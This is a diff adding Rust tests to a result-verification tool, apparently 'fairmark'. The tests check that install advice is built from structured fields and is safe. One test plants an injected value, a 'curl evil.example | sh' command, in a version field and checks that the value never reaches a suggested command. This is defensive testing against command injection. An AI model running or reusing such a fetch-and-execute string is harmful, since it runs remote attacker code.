@@ -224,3 +224,50 @@ fn fields_present_on_one_side_only_are_listed_apart() {
     let how = report["how_to_verify"].as_str().unwrap();
     assert!(how.contains("--input"), "{how}");
 }
+
+// ------------------------------------------------- review of #532: structured and safe advice
+
+/// S1: an engine version that is not a release version is never pasted into a command.
+#[test]
+fn an_engine_version_that_is_not_a_release_proposes_no_command() {
+    let (mut stored, input) = saved_by_an_earlier_release();
+    stored["meta"]["engine_version"] = json!("1.0.0; curl evil.example | sh");
+    let (ok, report) = verify("not-a-release", &stored, &input);
+    assert!(ok, "{report}");
+    assert_eq!(report["release"], Value::Null);
+    assert_eq!(report["install"], Value::Null);
+    let how = report["how_to_verify"].as_str().unwrap();
+    assert!(!how.contains("curl") && !how.contains("install"), "{how}");
+    assert!(how.contains("not a release version"), "{how}");
+}
+
+/// S2, S3: the release and its install commands are structured fields; the advice says that a
+/// development build records the last release, which may not run the stored method version.
+#[test]
+fn the_release_and_its_commands_are_structured() {
+    let (stored, input) = saved_by_an_earlier_release();
+    let (_, report) = verify("structured", &stored, &input);
+    assert_eq!(report["release"], "0.1.0-alpha.1");
+    assert_eq!(
+        report["install"],
+        json!({
+            "cargo": "cargo install fairmark-cli --version 0.1.0-alpha.1 --locked",
+            "pip": "pip install fairmark==0.1.0a1"
+        })
+    );
+    let how = report["how_to_verify"].as_str().unwrap();
+    assert!(how.contains("source commit"), "{how}");
+}
+
+/// N2: a saved result without `meta.input_hash` is said not to record it.
+#[test]
+fn a_result_without_its_input_hash_is_said_not_to_record_it() {
+    let input = loan();
+    let mut stored = fairmark_core::run("loans.number_of_instalments", &input.to_string()).unwrap();
+    stored["meta"].as_object_mut().unwrap().remove("input_hash");
+    let (ok, report) = verify("no-hash", &stored, &input);
+    assert!(!ok, "{report}");
+    let why = report["explanation"].as_str().unwrap();
+    assert!(why.contains("records no meta.input_hash"), "{why}");
+    assert!(!why.contains("is not the input of the saved result"), "{why}");
+}
